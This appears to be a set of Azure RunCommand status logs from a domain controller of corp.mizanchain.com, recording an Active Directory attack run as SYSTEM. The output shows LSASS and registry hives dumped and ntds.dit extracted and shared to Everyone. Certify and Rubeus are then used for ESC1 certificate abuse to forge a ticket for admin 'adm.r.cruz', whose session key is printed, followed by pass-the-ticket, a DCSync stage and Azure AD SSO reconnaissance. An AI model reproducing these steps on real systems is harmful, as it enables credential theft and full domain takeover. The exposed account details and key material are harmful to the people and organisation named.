@@ -1,0 +1,665 @@
+dc01 — Azure RunCommand (Microsoft.CPlat.Core.RunCommandWindows 1.1.23) Status output, 2026-12-06 20:25Z–22:26Z
+Source: /Packages/Plugins/Microsoft.CPlat.Core.RunCommandWindows/1.1.23/Status/{119..151}.status
+Hashes, PEM/key material and base64 blobs are REDACTED. Execute context = NT AUTHORITY\SYSTEM.
+
+### RunCommand_119  2026-12-06T20:25:17.0414067Z  (success)
+[StdOut] The operation completed successfully.
+
+The operation completed successfully.
+
+The operation completed successfully.
+
+hives: 3
+lsassdmp: 0
+Snapshot {5a4dba10-55ff-434a-a6c7-4c7cf1555422} unmounted.
+Snapshot {60e0a463-2aec-48b9-accd-53c48f859c14} unmounted.
+IFM media created successfully in C:\Temp\artx\ifm
+ifm: q
+C:\Windows\system32\ntdsutil.exe: q
+ntdsutil_exit=0
+181334899  C:\Temp\artx\lsass.dmp
+45056  C:\Temp\artx\SAM
+40960  C:\Temp\artx\SECURITY
+19472384  C:\Temp\artx\SYSTEM
+100663296  C:\Temp\artx\ifm\Active Directory\ntds.dit
+16384  C:\Temp\artx\ifm\Active Directory\ntds.jfm
+65536  C:\Temp\artx\ifm\registry\SECURITY
+19660800  C:\Temp\artx\ifm\registry\SYSTEM
+Share name        artx
+Path              C:\Temp\artx
+Remark            
+Maximum users     No limit
+Users             
+Caching           Manual caching of documents
+Permission        Everyone, READ
+
+The command completed successfully.
+
+Successfully processed 1 files; Failed processing 0 files
+[StdErr] 
+
+### RunCommand_120  2026-12-06T20:33:35.0134899Z  (success)
+[StdOut] Length FullName                                  
+   ------ --------                                  
+181334899 C:\Temp\artx\lsass.dmp                    
+    45056 C:\Temp\artx\SAM                          
+    40960 C:\Temp\artx\SECURITY                     
+ 19472384 C:\Temp\artx\SYSTEM                       
+100663296 C:\Temp\artx\ifm\Active Directory\ntds.dit
+    16384 C:\Temp\artx\ifm\Active Directory\ntds.jfm
+    65536 C:\Temp\artx\ifm\registry\SECURITY        
+ 19660800 C:\Temp\artx\ifm\registry\SYSTEM          
+
+
+
+
+Share name   Resource                        Remark
+
+-------------------------------------------------------------------------------
+IPC$                                         Remote IPC                        
+C$           C:\                             Default share                     
+D$           D:\                             Default share                     
+F$           F:\                             Default share                     
+ADMIN$       C:\Windows                      Remote Admin                      
+artx         C:\Temp\artx                    
+NETLOGON     F:\SYSVOL\sysvol\corp.mizanchain.com\SCRIPTS
+                                             Logon server share                
+SYSVOL       F:\SYSVOL\sysvol                Logon server share                
+The command completed successfully.
+
+C:\Temp\artx Everyone:(OI)(CI)(RX)
+             NT AUTHORITY\Authenticated Users:(I)(M)
+             NT AUTHORITY\Authenticated Users:(I)(OI)(CI)(IO)(M)
+             NT AUTHORITY\SYSTEM:(I)(OI)(CI)(F)
+             BUILTIN\Administrators:(I)(OI)(CI)(F)
+             BUILTIN\Users:(I)(OI)(CI)(RX)
+
+Successfully processed 1 files; Failed processing 0 files
+True
+[StdErr] 
+
+### RunCommand_121  2026-12-06T20:54:02.1227786Z  (success)
+[StdOut] === stage
+nt authority\system
+Certify.exe 995840
+mk.exe 1355264
+Rubeus.exe 474112
+=== CERTIFY
+
+=== PEM
+<REDACTED-PEM-BLOCK> | <REDACTED-PEM-BLOCK>
+4678
+[StdErr] 
+
+### RunCommand_122  2026-12-06T20:54:57.2458352Z  (success)
+[StdOut] ORP.MIZANCHAIN.COM
+	KerbTicket Encryption Type: AES-256-CTS-HMAC-SHA1-96
+	Ticket Flags 0x40a50000 -> forwardable renewable pre_authent ok_as_delegate name_canonicalize 
+	Start Time: 12/6/2026 18:04:04 (local)
+	End Time:   12/7/2026 3:49:10 (local)
+	Renew Time: 12/13/2026 17:49:10 (local)
+	Session Key Type: AES-256-CTS-HMAC-SHA1-96
+	Cache Flags: 0 
+	Kdc Called: dc01
+
+#6>	Client: dc01$ @ CORP.MIZANCHAIN.COM
+	Server: cifs/dc01 @ CORP.MIZANCHAIN.COM
+	KerbTicket Encryption Type: AES-256-CTS-HMAC-SHA1-96
+	Ticket Flags 0x40a50000 -> forwardable renewable pre_authent ok_as_delegate name_canonicalize 
+	Start Time: 12/6/2026 17:54:25 (local)
+	End Time:   12/7/2026 3:49:10 (local)
+	Renew Time: 12/13/2026 17:49:10 (local)
+	Session Key Type: AES-256-CTS-HMAC-SHA1-96
+	Cache Flags: 0 
+	Kdc Called: dc01
+
+#7>	Client: dc01$ @ CORP.MIZANCHAIN.COM
+	Server: dc01$ @ CORP.MIZANCHAIN.COM
+	KerbTicket Encryption Type: AES-256-CTS-HMAC-SHA1-96
+	Ticket Flags 0x40a50000 -> forwardable renewable pre_authent ok_as_delegate name_canonicalize 
+	Start Time: 12/6/2026 17:50:04 (local)
+	End Time:   12/7/2026 3:49:10 (local)
+	Renew Time: 12/13/2026 17:49:10 (local)
+	Session Key Type: AES-256-CTS-HMAC-SHA1-96
+	Cache Flags: 0 
+	Kdc Called: dc01
+
+#8>	Client: dc01$ @ CORP.MIZANCHAIN.COM
+	Server: LDAP/dc01.corp.mizanchain.com/corp.mizanchain.com @ CORP.MIZANCHAIN.COM
+	KerbTicket Encryption Type: AES-256-CTS-HMAC-SHA1-96
+	Ticket Flags 0x40a50000 -> forwardable renewable pre_authent ok_as_delegate name_canonicalize 
+	Start Time: 12/6/2026 17:49:34 (local)
+	End Time:   12/7/2026 3:49:10 (local)
+	Renew Time: 12/13/2026 17:49:10 (local)
+	Session Key Type: AES-256-CTS-HMAC-SHA1-96
+	Cache Flags: 0 
+	Kdc Called: dc01
+
+#9>	Client: dc01$ @ CORP.MIZANCHAIN.COM
+	Server: HOST/dc01.corp.mizanchain.com @ CORP.MIZANCHAIN.COM
+	KerbTicket Encryption Type: AES-256-CTS-HMAC-SHA1-96
+	Ticket Flags 0x40a50000 -> forwardable renewable pre_authent ok_as_delegate name_canonicalize 
+	Start Time: 12/6/2026 17:49:24 (local)
+	End Time:   12/7/2026 3:49:10 (local)
+	Renew Time: 12/13/2026 17:49:10 (local)
+	Session Key Type: AES-256-CTS-HMAC-SHA1-96
+	Cache Flags: 0 
+	Kdc Called: 
+
+#10>	Client: dc01$ @ CORP.MIZANCHAIN.COM
+	Server: LDAP/dc01 @ CORP.MIZANCHAIN.COM
+	KerbTicket Encryption Type: AES-256-CTS-HMAC-SHA1-96
+	Ticket Flags 0x40a50000 -> forwardable renewable pre_authent ok_as_delegate name_canonicalize 
+	Start Time: 12/6/2026 17:49:19 (local)
+	End Time:   12/7/2026 3:49:10 (local)
+	Renew Time: 12/13/2026 17:49:10 (local)
+	Session Key Type: AES-256-CTS-HMAC-SHA1-96
+	Cache Flags: 0 
+	Kdc Called: 
+
+#11>	Client: dc01$ @ CORP.MIZANCHAIN.COM
+	Server: ldap/dc01.corp.mizanchain.com @ CORP.MIZANCHAIN.COM
+	KerbTicket Encryption Type: AES-256-CTS-HMAC-SHA1-96
+	Ticket Flags 0x40a50000 -> forwardable renewable pre_authent ok_as_delegate name_canonicalize 
+	Start Time: 12/6/2026 17:49:10 (local)
+	End Time:   12/7/2026 3:49:10 (local)
+	Renew Time: 12/13/2026 17:49:10 (local)
+	Session Key Type: AES-256-CTS-HMAC-SHA1-96
+	Cache Flags: 0 
+	Kdc Called: 
+
+=== MARKER
+WROTE
+ARTEX-ESC1-DA 2026-12-06T20:54:56.6782614+00:00 host=dc01
+=== DIR
+
+
+    Directory: \\dc01\C$
+
+
+Mode                 LastWriteTime         Length Name                                                                 
+----                 -------------         ------ ----                                                                 
+d-----         12/4/2026  11:30 PM                AzureData                                                            
+d-----         12/4/2026  11:36 PM                CorpData                                                             
+d-----        11/12/2026  12:19 PM                inetpub                                                              
+d-----         12/4/2026  11:30 PM                Packages                                                             
+d-----          4/1/2024   7:02 AM                PerfLogs                                                             
+d-r---         12/6/2026   4:43 PM                Program Files
+[StdErr] 
+
+### RunCommand_123  2026-12-06T20:55:45.4156142Z  (success)
+[StdOut] <REDACTED-BLOB>==
+[StdErr] 
+
+### RunCommand_124  2026-12-06T20:56:30.028173Z  (success)
+[StdOut] REPLEN 1343
+<REDACTED-BLOB>=
+[StdErr] 
+
+### RunCommand_125  2026-12-06T20:57:00.7028491Z  (success)
+[StdOut] <REDACTED-BLOB>==
+=== KIRBIB64
+Exception calling "ReadAllBytes" with "1" argument(s): "Could not find file 'C:\Temp\ad2.kirbi'."
+At C:\Temp\job.ps1:25 char:1
++ [Convert]::ToBase64String([IO.File]::ReadAllBytes('C:\Temp\ad2.kirbi' ...
++ ~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
+    + CategoryInfo          : NotSpecified: (:) [], MethodInvocationException
+    + FullyQualifiedErrorId : FileNotFoundException
+[StdErr] 
+
+### RunCommand_126  2026-12-06T20:57:47.6569015Z  (success)
+[StdOut] nt authority\system
+False
+[StdErr] 
+
+### RunCommand_127  2026-12-06T20:58:19.2563133Z  (success)
+[StdOut] === SANLINES
+=== ASKTGT
+
+   ______        _                      
+  (_____ \      | |                     
+   _____) )_   _| |__  _____ _   _  ___ 
+  |  __  /| | | |  _ \| ___ | | | |/___)
+  | |  \ \| |_| | |_) ) ____| |_| |___ |
+  |_|   |_|____/|____/|_____)____/(___/
+
+  v2.3.3 
+
+[*] Action: Ask TGT
+
+[!] Failed to find certificate for C:\Temp\ad.pfx
+
+=== SIZE
+[StdErr] 
+
+### RunCommand_128  2026-12-06T20:58:50.2598184Z  (success)
+[StdOut] === LS
+
+Name        Length 
+----        ------ 
+artx               
+ad.pem      4678   
+Certify.exe 995840 
+job.ps1     170    
+mk.exe      1355264
+rep.txt     1343   
+rep2.txt    1130   
+Rubeus.exe  474112 
+
+
+
+=== DUMPHEAD
+  0000  ...
+  04a7
+    0000  30 82 04 a3 02 01 00 02  82 01 01 00 b9 51 d2 bb   0............Q..
+    0010  c1 bb 79 b7 53 25 f1 3d  da 15 55 fe ac fb 14 ec   ..y.S%.=..U.....
+    0020  50 19 a4 a9 54 cf f4 9e  59 41 a7 65 6f 87 ca 4f   P...T...YA.eo..O
+    0030  84 aa d3 f7 94 bc 2f 5b  a3 9a 8e c1 87 d2 68 ef   ....../[......h.
+    0040  8d ba 26 36 67 68 b8 d1  f4 62 e3 f7 13 ae 64 14   ..&6gh...b....d.
+    0050  68 e7 72 1b 30 9e 87 2b  cc cf 70 bf b6 09 a2 30   h.r.0..+..p....0
+    0060  32 84 ed 34 5c 3a 88 d1  cc d3 f4 1f f8 92 03 b7   2..4\:..........
+    0070  f4 ea 0e 54 d7 32 3a 89  7e 53 23 11 4b ef e2 61   ...T.2:.~S#.K..a
+    0080  14 89 6b 0d 97 04 a9 d3  b0 a0 16 4f cc 22 27 c9   ..k........O."'.
+    0090  6e 3a d2 63 25 e2 b5 5b  9a c7 2a 9f 55 3e 61 e9   n:.c%..[..*.U>a.
+    00a0  00 20 92 75 c0 d5 b1 62  27 c6 6e fd db 4d 25 cf   . .u...b'.n..M%.
+    00b0  69 50 d1 67 f5 97 52 11  db 82 5f c2 38 b4 78 66   iP.g..R..._.8.xf
+    00c0  30 ca 47 bd b1 61 fe f5  1c 18 7a a4 c3 5c f2 94   0.G..a....z..\..
+    00d0  46 1c b8 56 45 0b 1c 56  5d fc 95 59 d5 86 4c bf   F..VE..V]..Y..L.
+    00e0  a1 52 44 4c 29 85 80 58  b0 c2 5f d7 ed bc c3 62   .RDL)..X.._.
+[StdErr] 
+
+### RunCommand_129  2026-12-06T20:59:22.18747Z  (success)
+[StdOut] === REQ_PFX
+
+  --machine               Request as the machine account
+  --output-pem            Output certificate in PEM format
+  --output-csr            Output certificate signing request (CSR)
+  --install               Install certificate in the current store
+  --web                   Use HTTP web enrollment instead of RPC/DCOM
+  --web-host              Web enrollment host if different from the CA server (e.g.,
+                          ca-web.corp.local)
+  --https                 Use HTTPS for web enrollment
+  --out-file              Redirect all output streams to a file (format: FILE-PATH)
+  --quiet                 Omit printing the Certify logo
+
+
+Certify completed in 00:00:00.0599632
+
+=== PFX
+=== TGT
+
+   ______        _                      
+  (_____ \      | |                     
+   _____) )_   _| |__  _____ _   _  ___ 
+  |  __  /| | | |  _ \| ___ | | | |/___)
+  | |  \ \| |_| | |_) ) ____| |_| |___ |
+  |_|   |_|____/|____/|_____)____/(___/
+
+  v2.3.3 
+
+[*] Action: Ask TGT
+
+[!] Failed to find certificate for C:\Temp\ad3.pfx
+
+=== KIRBI
+[StdErr] 
+
+### RunCommand_130  2026-12-06T21:00:08.4405585Z  (success)
+[StdOut] ERROR(S):
+  Required option 'ca' is missing.
+  Required option 'template' is missing.
+
+  --ca                    Required. Target certificate authority (format: SERVER\CA-NAME)
+  --username              Username for operation
+  --password              Password for operation
+  --template              Required. Target certificate template
+  --subject               Target subject name
+  --upn                   Target subject alternative name (UPN)
+  --dns                   Target subject alternative name (DNS)
+  --email                 Target subject alternative name (Email)
+  --sid-url               Target subject alternative SID (URL format)
+  --sid                   Target subject alternative SID
+  --application-policy    Target application policy
+  --key-size              (Default: 2048) Key size for the private key
+  --machine               Request as the machine account
+  --output-pem            Output certificate in PEM format
+  --output-csr            Output certificate signing request (CSR)
+  --install               Install certificate in the current store
+  --web                   Use HTTP web enrollment instead of RPC/DCOM
+  --web-host              Web enrollment host if different from the CA server (e.g.,
+                          ca-web.corp.local)
+  --https                 Use HTTPS for web enrollment
+  --out-file              Redirect all output streams to a file (format: FILE-PATH)
+  --quiet                 Omit printing the Certify logo
+
+
+Certify completed in 00:00:00.0724605
+[StdErr] 
+
+### RunCommand_131  2026-12-06T21:01:00.2231231Z  (success)
+[StdOut] === REQTAIL
+<REDACTED-BLOB>==
+
+Certify completed in 00:00:04.2042349
+
+B64LEN 4040
+PFX 3028
+=== TGT
+
+   ______        _                      
+  (_____ \      | |                     
+   _____) )_   _| |__  _____ _   _  ___ 
+  |  __  /| | | |  _ \| ___ | | | |/___)
+  | |  \ \| |_| | |_) ) ____| |_| |___ |
+  |_|   |_|____/|____/|_____)____/(___/
+
+  v2.3.3 
+
+[*] Action: Ask TGT
+
+[*] Using PKINIT with etype rc4_hmac and subject: CN=adm.r.cruz 
+[*] Building AS-REQ (w/ PKINIT preauth) for: 'corp.mizanchain.com\adm.r.cruz'
+[*] Using domain controller: 10.10.1.10:88
+
+[X] KRB-ERROR (66) : KDC_ERR_CERTIFICATE_MISMATCH
+
+
+=== KIRBI
+[StdErr] 
+
+### RunCommand_132  2026-12-06T21:01:41.0243766Z  (success)
+[StdOut] === adm.r.cruz
+count=1
+SAM=adm.r.cruz UPN=adm.r.cruz@mizanchain.com SID=S-1-5-21-2125119760-3374649821-188723107-1127 DN=CN=Renzon Cruz (admin),OU=Admins,OU=MizanChain,DC=corp,DC=mizanchain,DC=com
+=== byUPN
+count=0
+[StdErr] 
+
+### RunCommand_133  2026-12-06T21:02:35.1323712Z  (success)
+[StdOut] B64LEN 4200
+PFX 3149
+=== TGT
+
+   ______        _                      
+  (_____ \      | |                     
+   _____) )_   _| |__  _____ _   _  ___ 
+  |  __  /| | | |  _ \| ___ | | | |/___)
+  | |  \ \| |_| | |_) ) ____| |_| |___ |
+  |_|   |_|____/|____/|_____)____/(___/
+
+  v2.3.3 
+
+[*] Action: Ask TGT
+
+[*] Using PKINIT with etype rc4_hmac and subject: CN=Renzon Cruz (admin) 
+[*] Building AS-REQ (w/ PKINIT preauth) for: 'corp.mizanchain.com\adm.r.cruz'
+[*] Using domain controller: 10.10.1.10:88
+
+[X] KRB-ERROR (14) : KDC_ERR_ETYPE_NOTSUPP
+
+
+=== KIRBI
+[StdErr] 
+
+### RunCommand_134  2026-12-06T21:03:02.3510433Z  (success)
+[StdOut] <REDACTED-BLOB>=
+
+[*] Ticket written to C:\Temp\ad4.kirbi
+
+
+  ServiceName              :  krbtgt/corp.mizanchain.com
+  ServiceRealm             :  CORP.MIZANCHAIN.COM
+  UserName                 :  adm.r.cruz (NT_PRINCIPAL)
+  UserRealm                :  CORP.MIZANCHAIN.COM
+  StartTime                :  12/6/2026 9:03:01 PM
+  EndTime                  :  12/7/2026 7:03:01 AM
+  RenewTill                :  12/13/2026 9:03:01 PM
+  Flags                    :  name_canonicalize, pre_authent, initial, renewable, forwardable
+  KeyType                  :  aes256_cts_hmac_sha1
+  Base64(key)              :  W3XEQwSXY0QLpamEe60VhL935USdwNJ/0sJrClWAHPY=
+  ASREP (key)              :  <REDACTED-HASH>
+
+
+=== KIRBI
+1748
+[StdErr] 
+
+### RunCommand_135  2026-12-06T21:03:30.3714609Z  (success)
+[StdOut] nt authority\system
+[StdErr] 
+
+### RunCommand_136  2026-12-06T21:04:04.4680469Z  (success)
+[StdOut] === PURGE
+
+Current LogonId is 0:0x3e7
+	Deleting all tickets:
+	Ticket(s) purged!
+
+=== PTT
+
+   ______        _                      
+  (_____ \      | |                     
+   _____) )_   _| |__  _____ _   _  ___ 
+  |  __  /| | | |  _ \| ___ | | | |/___)
+  | |  \ \| |_| | |_) ) ____| |_| |___ |
+  |_|   |_|____/|____/|_____)____/(___/
+
+  v2.3.3 
+
+
+[*] Action: Import Ticket
+[+] Ticket successfully imported!
+
+=== KLIST
+#0>	Client: adm.r.cruz @ CORP.MIZANCHAIN.COM
+	Server: krbtgt/corp.mizanchain.com @ CORP.MIZANCHAIN.COM
+=== MARKER
+powershell.exe : Out-File : The specified network name is no longer available.
+At C:\Packages\Plugins\Microsoft.CPlat.Core.RunCommandWindows\1.1.23\Downloads\script36.ps1:2 char:49
++ ... b.ps1',$b); & powershell -NoProfile -ExecutionPolicy Bypass -File C:\ ...
++                 ~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
+    + CategoryInfo          : NotSpecified: (Out-File : The ...nger available.:String) [], RemoteException
+    + FullyQualifiedErrorId : NativeCommandError
+ 
+At C:\Temp\job.ps1:10 char:51
++ ... Format o) | Out-File -Encoding ascii \\dc01\C$\Windows\Temp\artex_esc ...
++                 ~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
+    + CategoryInfo          : OpenError: (:) [Out-File], IOException
+    + FullyQualifiedErrorId : FileOpenFailure,Microsoft.PowerShell.Commands.OutFileCommand
+ 
+rc=0
+Get-Content : Cannot find path '\\dc01\C$\Windows\Temp\artex_esc1_marker3.txt' because it does not exist.
+At C:\Temp\job.ps1:11 char:21
++ ... TEXITCODE"; Get-Content \\dc01\C$\Windows\Temp\artex_esc1_marker3.txt ...
++                 ~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
+    + CategoryInfo          : ObjectNotFound: (\\dc01\C$\Windo...sc1_marker3.txt:String) [Get-Content], ItemNotFoundEx 
+   ception
+    + FullyQualifiedErrorId : PathNotFound,Microsoft.PowerShell.Commands.GetContentCommand
+ 
+=== DCSYNC
+[StdErr] 
+
+### RunCommand_137  2026-12-06T21:04:36.1913116Z  (success)
+[StdOut] === KLIST
+#0>	Client: adm.r.cruz @ CORP.MIZANCHAIN.COM
+	Server: krbtgt/CORP.MIZANCHAIN.COM @ CORP.MIZANCHAIN.COM
+#1>	Client: adm.r.cruz @ CORP.MIZANCHAIN.COM
+	Server: krbtgt/corp.mizanchain.com @ CORP.MIZANCHAIN.COM
+=== DIR
+dir : Cannot find path '\\dc01\C$' because it does not exist.
+At C:\Temp\job.ps1:3 char:12
++ "=== DIR"; dir \\dc01\C$ 2>&1 | Select-Object -First 3 | Out-String
++            ~~~~~~~~~~~~~~~~~~
+    + CategoryInfo          : ObjectNotFound: (\\dc01\C$:String) [Get-ChildItem], ItemNotFoundException
+    + FullyQualifiedErrorId : PathNotFound,Microsoft.PowerShell.Commands.GetChildItemCommand
+ 
+
+=== TGS
+[*] Action: Ask TGS
+=== DIR2
+dir : Cannot find path '\\dc01\C$' because it does not exist.
+At C:\Temp\job.ps1:5 char:13
++ "=== DIR2"; dir \\dc01\C$ 2>&1 | Select-Object -First 3 | Out-String
++             ~~~~~~~~~~~~~~~~~~
+    + CategoryInfo          : ObjectNotFound: (\\dc01\C$:String) [Get-ChildItem], ItemNotFoundException
+    + FullyQualifiedErrorId : PathNotFound,Microsoft.PowerShell.Commands.GetChildItemCommand
+[StdErr] 
+
+### RunCommand_138  2026-12-06T21:05:23.2549752Z  (success)
+[StdOut] <REDACTED-BLOB>=
+[StdErr] 
+
+### RunCommand_139  2026-12-06T21:05:54.1720111Z  (success)
+[StdOut] [Convert]::ToBase64String([IO.File]::ReadAllBytes(C:\Temp\ad4.kirbi))
+[StdErr] 
+
+### RunCommand_140  2026-12-06T21:06:26.092144Z  (success)
+[StdOut] <REDACTED-BLOB>=
+[StdErr] 
+
+### RunCommand_141  2026-12-06T21:06:56.9537925Z  (success)
+[StdOut] <REDACTED-BLOB>=
+[StdErr] 
+
+### RunCommand_142  2026-12-06T21:07:28.4810533Z  (success)
+[StdOut] <REDACTED-BLOB>=
+[StdErr] 
+
+### RunCommand_143  2026-12-06T21:08:13.3736388Z  (success)
+[StdOut] <REDACTED-BLOB>=
+[StdErr] 
+
+### RunCommand_144  2026-12-06T21:11:00.2463582Z  (success)
+[StdOut] The command completed successfully.
+
+rc=0
+[StdErr] 
+
+### RunCommand_145  2026-12-06T21:12:04.4872845Z  (success)
+[StdOut] powershell.exe : Exception calling "FindOne" with "0" argument(s): "A local error has occurred.
+At C:\Packages\Plugins\Microsoft.CPlat.Core.RunCommandWindows\1.1.23\Downloads\script45.ps1:2 char:49
++ ... b.ps1',$b); & powershell -NoProfile -ExecutionPolicy Bypass -File C:\ ...
++                 ~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
+    + CategoryInfo          : NotSpecified: (Exception calli...r has occurred.:String) [], RemoteException
+    + FullyQualifiedErrorId : NativeCommandError
+ 
+"
+At C:\Temp\job.ps1:6 char:1
++ $r=$s.FindOne()
++ ~~~~~~~~~~~~~~~
+    + CategoryInfo          : NotSpecified: (:) [], MethodInvocationException
+    + FullyQualifiedErrorId : DirectoryServicesCOMException
+ 
+Cannot index into a null array.
+At C:\Temp\job.ps1:7 char:1
++ "PGID=" + $r.Properties['primaryGroupID'][0] + " UAC=" + $r.Propertie ...
++ ~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
+    + CategoryInfo          : InvalidOperation: (:) [], RuntimeException
+    + FullyQualifiedErrorId : NullArray
+ 
+Cannot index into a null array.
+At C:\Temp\job.ps1:8 char:1
++ $r.Properties['memberOf'] | % { $_ }
++ ~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
+    + CategoryInfo          : InvalidOperation: (:) [], RuntimeException
+    + FullyQualifiedErrorId : NullArray
+[StdErr] 
+
+### RunCommand_146  2026-12-06T21:18:05.9464653Z  (success)
+[StdOut] nt authority\system
+rc=0
+[StdErr] Get-Service : Cannot find any service with service name 'ADSync'.
+At C:\Packages\Plugins\Microsoft.CPlat.Core.RunCommandWindows\1.1.23\Downloads\script46.ps1:1 char:9
++ whoami; Get-Service ADSync | Select-Object -Property Name,Status; Sta ...
++         ~~~~~~~~~~~~~~~~~~
+    + CategoryInfo          : ObjectNotFound: (ADSync:String) [Get-Service], ServiceCommandException
+    + FullyQualifiedErrorId : NoServiceFoundForGivenName,Microsoft.PowerShell.Commands.GetServiceCommand
+ 
+Start-ADSyncSyncCycle : The term 'Start-ADSyncSyncCycle' is not recognized as the name of a cmdlet, function, script 
+file, or operable program. Check the spelling of the name, or if a path was included, verify that the path is correct 
+and try again.
+At C:\Packages\Plugins\Microsoft.CPlat.Core.RunCommandWindows\1.1.23\Downloads\script46.ps1:1 char:67
++ ...  | Select-Object -Property Name,Status; Start-ADSyncSyncCycle -Policy ...
++                                             ~~~~~~~~~~~~~~~~~~~~~
+    + CategoryInfo          : ObjectNotFound: (Start-ADSyncSyncCycle:String) [], CommandNotFoundException
+    + FullyQualifiedErrorId : CommandNotFoundException
+
+### RunCommand_147  2026-12-06T21:18:33.2695052Z  (success)
+[StdOut] nt authority\system
+[StdErr] 
+
+### RunCommand_148  2026-12-06T21:19:22.509155Z  (success)
+[StdOut] 
+[StdErr] Get-Service : Cannot find any service with service name 'ADSync'.
+At C:\Packages\Plugins\Microsoft.CPlat.Core.RunCommandWindows\1.1.23\Downloads\script48.ps1:1 char:1
++ Get-Service ADSync | Select-Object Name,Status | Out-String
++ ~~~~~~~~~~~~~~~~~~
+    + CategoryInfo          : ObjectNotFound: (ADSync:String) [Get-Service], ServiceCommandException
+    + FullyQualifiedErrorId : NoServiceFoundForGivenName,Microsoft.PowerShell.Commands.GetServiceCommand
+
+### RunCommand_149  2026-12-06T21:19:54.849242Z  (success)
+[StdOut] nt authority\system
+
+rc=0
+[StdErr] Get-Service : Cannot find any service with service name 'ADSync'.
+At C:\Packages\Plugins\Microsoft.CPlat.Core.RunCommandWindows\1.1.23\Downloads\script49.ps1:1 char:9
++ whoami; Get-Service ADSync | Select-Object Name,Status | Out-String;  ...
++         ~~~~~~~~~~~~~~~~~~
+    + CategoryInfo          : ObjectNotFound: (ADSync:String) [Get-Service], ServiceCommandException
+    + FullyQualifiedErrorId : NoServiceFoundForGivenName,Microsoft.PowerShell.Commands.GetServiceCommand
+ 
+Start-ADSyncSyncCycle : The term 'Start-ADSyncSyncCycle' is not recognized as the name of a cmdlet, function, script 
+file, or operable program. Check the spelling of the name, or if a path was included, verify that the path is correct 
+and try again.
+At C:\Packages\Plugins\Microsoft.CPlat.Core.RunCommandWindows\1.1.23\Downloads\script49.ps1:1 char:70
++ ... Select-Object Name,Status | Out-String; Start-ADSyncSyncCycle -Policy ...
++                                             ~~~~~~~~~~~~~~~~~~~~~
+    + CategoryInfo          : ObjectNotFound: (Start-ADSyncSyncCycle:String) [], CommandNotFoundException
+    + FullyQualifiedErrorId : CommandNotFoundException
+
+### RunCommand_150  2026-12-06T22:26:24.8933819Z  (success)
+[StdOut] whoami: nt authority\system
+== AD computers ==
+== AZUREAD objects ==
+== sso computer detail ==
+== ADFS svc ==
+== AADInternals module ==
+
+== egress 443 to login ==
+True
+== PSGallery reachable ==
+True
+done
+[StdErr] 
+
+### RunCommand_151  2026-12-06T22:26:50.2261662Z  (transitioning)
+[StdOut] WARNING: Error initializing default drive: 'A call to SSPI failed, see inner exception.'.
+AD module: 1.0.1.0
+== computers (all) ==
+== AZUREAD* ==
+== sso detail ==
+== LSA secret names for SSO ==
+== install AADInternals ==
+[StdErr] Get-ADComputer : A call to SSPI failed, see inner exception.
+At C:\Packages\Plugins\Microsoft.CPlat.Core.RunCommandWindows\1.1.23\Downloads\script51.ps1:5 char:2
++ (Get-ADComputer -Filter * -Properties OperatingSystem | ForEach-Objec ...
++  ~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
+    + CategoryInfo          : SecurityError: (:) [Get-ADComputer], AuthenticationException
+    + FullyQualifiedErrorId : ActiveDirectoryCmdlet:System.Security.Authentication.AuthenticationException,Microsoft.A 
+   ctiveDirectory.Management.Commands.GetADComputer
+ 
+Get-ADObject : A call to SSPI failed, see inner exception.
+At C:\Packages\Plugins\Microsoft.CPlat.Core.RunCommandWindows\1.1.23\Downloads\script51.ps1:7 char:1
++ Get-ADObject -Filter {Name -like '*AZUREAD*'} -Properties * | ForEach ...
++ ~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
+    + CategoryInfo          : SecurityError: (:) [Get-ADObject], AuthenticationException
+    + FullyQualifiedErrorId : ActiveDirectoryCmdlet:System.Security.Authentication.AuthenticationException,Microsoft.A 
+   ctiveDirectory.Management.Commands.GetADObject
+ 
+Get-ADComputer : A call to SSPI failed, see inner exception.
+At C:\Packages\Plugins\Microsoft.CPlat.Core.RunCommandWindows\1.1.23\Downloads\script51.ps1:9 char:1
++ Get-ADComputer 'AZUREADSSOACC$' -Properties * -ErrorAction SilentlyCo ...
++ ~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
+    + CategoryInfo          : SecurityError: (AZUREADSSOACC$:ADComputer) [Get-ADComputer], AuthenticationException
+    + FullyQualifiedErrorId : ActiveDirectoryCmdlet:System.Security.Authentication.AuthenticationException,Microsoft.A 
+   ctiveDirectory.Management.Commands.GetADComputer
